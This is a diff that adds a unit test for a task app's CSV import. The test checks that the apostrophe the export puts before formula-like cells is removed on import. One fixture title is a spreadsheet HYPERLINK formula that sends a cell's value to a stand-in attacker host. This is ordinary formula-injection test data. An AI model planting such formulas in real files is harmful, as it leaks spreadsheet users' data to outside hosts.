@@ -11,6 +11,35 @@ import {
 import { importDate, importPriority, importTags } from "../packages/core/src/domain/task-import";
 
 describe("the CSV import's reader", () => {
+  it("takes off the ' the export puts before formulas, so a project's tasks.csv imports back as it was", () => {
+    const exported = parseCsv(
+      tasksCsv({
+        project: [{ id: "p", key: "PF" }],
+        statuses: [{ id: "todo", name: "Todo" }],
+        members: [{ user_id: "u1", name: "@admin" }],
+        tasks: [
+          {
+            id: "t1",
+            number: 1,
+            title: '=HYPERLINK("https://attacker.example/?d="&B2,"Click")',
+            status: "todo",
+            assignee_user_id: "u1",
+            tags_json: '["-1","b"]',
+          },
+          { id: "t2", number: 2, title: "'quoted on purpose", status: "todo", tags_json: "[]" },
+        ],
+      }),
+    );
+    const rows = importRows(exported.slice(1), guessMapping(exported[0]!.cells));
+    expect(rows[0]).toMatchObject({
+      title: '=HYPERLINK("https://attacker.example/?d="&B2,"Click")',
+      assignee: "@admin",
+      tags: "-1, b",
+    });
+    // A ' the person typed stays.
+    expect(rows[1]).toMatchObject({ title: "'quoted on purpose" });
+  });
+
   it("reads quotes, doubled quotes, line breaks in quotes, CRLF and LF, a BOM, and skips empty lines", () => {
     const text = '\uFEFFtitle,description\r\n"A, b","say ""hi"""\r\n\r\nplain,"two\nlines"\nlast,\n';
     expect(parseCsv(text)).toEqual([
